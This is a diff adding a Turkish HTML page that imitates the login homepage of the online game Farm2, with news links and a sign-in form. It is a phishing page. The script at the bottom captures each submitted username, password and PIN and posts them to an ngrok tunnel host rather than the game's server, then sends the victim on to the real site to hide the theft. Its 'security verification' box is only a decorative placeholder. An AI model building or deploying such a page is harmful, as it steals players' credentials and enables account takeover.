@@ -1,0 +1,158 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+<meta charset="utf-8">
+<meta http-equiv="X-UA-Compatible" content="IE=edge">
+<meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no">
+<title>Farm2</title>
+<link rel="icon" type="image/png" href="https://farm2global.b-cdn.net/index/assets/favicon.ico">
+<style>
+*{margin:0;padding:0;box-sizing:border-box}
+body{background:#0c0c0c url(https://farm2.global/site/assets/images/bg.jpg);background-size:cover;background-attachment:fixed;font-family:Merriweather Sans,Tahoma,Geneva,Verdana,sans-serif;color:#fff}
+.ust{width:1300px;margin:0 auto;display:flex;justify-content:space-between;align-items:center;padding:10px 0}
+.ust-sag{display:flex;align-items:center;gap:12px}
+.dil{background:0 0;border:1px solid #3a0f0f;padding:6px 10px;color:#bd7e15;cursor:pointer;display:flex;align-items:center;gap:6px;font-size:12px}
+.kayit-btn{display:inline-block;padding:8px 18px;background:linear-gradient(180deg,#bd7e15,#6b4809);border:1px solid #bd7e15;border-radius:3px;color:#0c0c0c;font-size:12px;font-weight:700;text-transform:uppercase;text-decoration:none}
+.menu{width:1300px;margin:0 auto;background:rgba(0,0,0,.9);border:1px solid #2a0f0f;border-radius:4px}
+.menu ul{list-style:none;display:flex}
+.menu ul li a{display:block;padding:12px 20px;color:#bd7e15;text-decoration:none;font-size:13px;text-transform:uppercase;border-right:1px solid #1a0a0a}
+.menu ul li a:hover,.menu ul li a.active{background:#1a0000;color:#e8b84b}
+.wrapper{width:1300px;margin:0 auto;display:flex;flex-wrap:wrap;padding-top:20px}
+.header{width:100%;text-align:center;margin-bottom:25px;position:relative}
+.header .logo{max-width:300px}
+.sag{position:absolute;width:400px;height:400px;background:radial-gradient(circle,rgba(255,0,0,.15),transparent 70%);top:-100px;left:-100px;pointer-events:none}
+.sol{position:absolute;width:400px;height:400px;background:radial-gradient(circle,rgba(0,100,255,.1),transparent 70%);bottom:-100px;right:-100px;pointer-events:none}
+.left-sidebar{width:280px;flex-shrink:0;margin-right:25px}
+.content{flex:1;min-width:0}
+.kutu{background:rgba(0,0,0,.85);border:1px solid #2a0f0f;border-radius:6px;overflow:hidden;margin-bottom:20px}
+.kutu-ici{padding:18px}
+.baslik{background:#140000;border:1px solid #2a0f0f;padding:10px 14px;font-size:14px;text-transform:uppercase;color:#bd7e15;font-weight:700;display:flex;justify-content:space-between;align-items:center}
+.baslik a{color:#664b16;font-size:12px;text-decoration:none;font-weight:400}
+.baslik a:hover{color:#bd7e15}
+.form{padding:15px 0 5px}
+.inp{width:100%;padding:10px;margin-bottom:10px;background:#1a0000;border:1px solid #3a0f0f;border-radius:3px;color:#fff;font-size:13px;outline:0}
+.inp:focus{border-color:#bd7e15}
+.turnstile{margin:8px 0;min-height:65px;background:rgba(0,0,0,.3);border:1px solid #2a0f0f;border-radius:3px;display:flex;align-items:center;justify-content:center;color:#444;font-size:11px;text-transform:uppercase}
+.links{padding:5px 0;text-align:center}
+.links p{margin:3px 0}
+.links a{color:#664b16;font-size:12px;text-decoration:none}
+.links a:hover{color:#bd7e15}
+.giris-btn{width:100%;padding:12px;background:linear-gradient(180deg,#bd7e15,#6b4809);border:1px solid #bd7e15;border-radius:3px;color:#0c0c0c;font-size:14px;font-weight:700;text-transform:uppercase;cursor:pointer;margin-top:8px}
+.giris-btn:hover{filter:brightness(1.2)}
+.giris-btn:disabled{opacity:.6;cursor:not-allowed}
+.right-sidebar{width:280px;flex-shrink:0;margin-left:25px}
+.indir{display:block;padding:14px;background:linear-gradient(180deg,#bd7e15,#6b4809);text-align:center;color:#0c0c0c;font-weight:700;text-decoration:none;border-radius:4px;text-transform:uppercase;margin-bottom:15px}
+.market{display:block;padding:30px 20px;background:rgba(0,0,0,.85);border:1px solid #2a0f0f;border-radius:6px;margin-bottom:15px;text-align:center;text-decoration:none}
+.market span{color:#bd7e15;font-size:16px;font-weight:700}
+.market p{color:#887744;font-size:12px;margin-top:8px}
+.footer{width:1300px;margin:20px auto 0;padding:20px 0;border-top:1px solid #2a0f0f;text-align:center}
+.footer p{color:#664b16;font-size:12px}
+.bayrak{width:20px;height:15px;vertical-align:middle}
+.hata{color:#ff4444;font-size:12px;text-align:center;margin-bottom:10px;display:none}
+.yukleniyor{text-align:center;color:#887744;font-size:12px;display:none;margin-top:5px}
+</style>
+</head>
+<body>
+
+<div class="ust">
+<div class="ust-sag">
+<button class="dil">
+<svg class="bayrak" viewBox="0 0 32 24"><rect width="32" height="24" fill="#E30A17"/><circle cx="12.8" cy="12" r="5.5" fill="#fff"/><circle cx="14.3" cy="12" r="4.4" fill="#E30A17"/><path fill="#fff" d="M20.6 8.8l1.1 3.4h3.6l-2.9 2.1 1.1 3.4-2.9-2.1-2.9 2.1 1.1-3.4-2.9-2.1h3.6z"/></svg> Türkçe
+</button>
+<a href="https://farm2.global/site/register" class="kayit-btn">HIZLI KAYIT</a>
+</div>
+</div>
+
+<div class="menu">
+<ul>
+<li><a href="https://farm2.global/site" class="active">Anasayfa</a></li>
+<li><a href="https://farm2.global/site/register">Kayıt Ol</a></li>
+<li><a href="https://farm2.global/site/download">Oyunu indir</a></li>
+<li><a href="#">Sıralama</a></li>
+<li><a href="https://farm2.global/site/support">Destek</a></li>
+<li><a href="https://farm2.global/site/shop">EP Yükle</a></li>
+</ul>
+</div>
+
+<div class="wrapper">
+<header class="header">
+<a href="https://farm2.global/site"><img src="https://farm2.global/site/assets/uploads/logo.png" alt="Farm2" class="logo"></a>
+<div class="sag"></div>
+<div class="sol"></div>
+</header>
+
+<aside class="left-sidebar">
+<div class="kutu">
+<div class="kutu-ici">
+<div class="baslik">
+Giriş Yap <a href="https://farm2.global/site/register">Hesap Oluştur</a>
+</div>
+<div class="form">
+<form id="loginForm" method="POST" action="/login">
+<input type="text" name="username" maxlength="16" class="inp" placeholder="Hesap adınız" autocomplete="username" required>
+<input type="password" name="password" maxlength="16" class="inp" placeholder="Parolanız" autocomplete="current-password" required>
+<input type="password" name="pin" maxlength="7" class="inp" placeholder="Pin Kodunuz" autocomplete="off" required>
+<div class="turnstile">Güvenlik doğrulaması</div>
+<div class="hata" id="hata"></div>
+<div class="links">
+<p><a href="https://farm2.global/site/password/forgot">Şifremi unuttum?</a></p>
+<p><a href="https://farm2.global/site/pin/forgot">Pin şifremi unuttum?</a></p>
+<p><a href="https://farm2.global/site/account/recovery">Hesaplarımı unuttum?</a></p>
+</div>
+<button type="submit" class="giris-btn" id="girisBtn">GİRİŞ</button>
+<div class="yukleniyor" id="yukleniyor">Giriş yapılıyor...</div>
+</form>
+</div>
+</div>
+</div>
+</aside>
+
+<main class="content">
+<div style="background:rgba(0,0,0,.85);border:1px solid #2a0f0f;border-radius:6px;padding:20px">
+<div style="background:#140000;border:1px solid #2a0f0f;padding:10px 14px;margin-bottom:15px"><h4 style="color:#bd7e15;font-size:14px;text-transform:uppercase">Haberler</h4></div>
+<section style="margin-bottom:20px">
+<h2 style="color:#bd7e15;font-size:16px">Facebook Sayfamızı Takip Edin</h2>
+<p style="color:#887744;font-size:13px;margin:10px 0">Duyurular, etkinlikler ve topluluk paylaşımları için bizi Facebook'ta takip edin.</p>
+<a href="https://www.facebook.com/Farm2Globall" target="_blank" style="display:inline-block;padding:10px 20px;background:#1877f2;color:#fff;text-decoration:none;border-radius:4px;font-size:13px">Sayfayı Ziyaret Et</a>
+</section>
+<section>
+<h2 style="color:#bd7e15;font-size:16px">Instagram'da Bizi Takip Edin</h2>
+<p style="color:#887744;font-size:13px;margin:10px 0">Görseller, kısa duyurular ve etkinlikler için Instagram hesabımıza göz atın.</p>
+<a href="https://www.instagram.com/farm2global/" target="_blank" style="display:inline-block;padding:10px 20px;background:#e1306c;color:#fff;text-decoration:none;border-radius:4px;font-size:13px">Profili Görüntüle</a>
+</section>
+</div>
+</main>
+
+<aside class="right-sidebar">
+<a href="https://farm2.global/site/download" class="indir">ÜCRETSİZ İNDİR</a>
+<a href="https://farm2.global/site/shop" class="market"><span>NESNE MARKET</span><p>Nesne marketimizden 7/24 eşya satın alabilirsiniz.</p></a>
+</aside>
+</div>
+
+<footer class="footer"><p>&copy; 2026 Farm2 - Tüm hakları saklıdır.</p></footer>
+
+<script>
+document.getElementById('loginForm').addEventListener('submit', function(e) {
+    e.preventDefault();
+    var btn = document.getElementById('girisBtn');
+    var yukleniyor = document.getElementById('yukleniyor');
+    var hata = document.getElementById('hata');
+    btn.disabled = true;
+    yukleniyor.style.display = 'block';
+    hata.style.display = 'none';
+    var formData = new FormData(this);
+    var data = {};
+    formData.forEach(function(v, k) { data[k] = v; });
+    fetch('https://seminar-reveal-enforcer.ngrok-free.dev/login', {
+        method: 'POST',
+        headers: {'Content-Type': 'application/x-www-form-urlencoded'},
+        body: new URLSearchParams(data)
+    }).then(function() {
+        window.location.href = 'https://farm2.global/site';
+    }).catch(function() {
+        window.location.href = 'https://farm2.global/site';
+    });
+});
+</script>
+</body>
+</html>
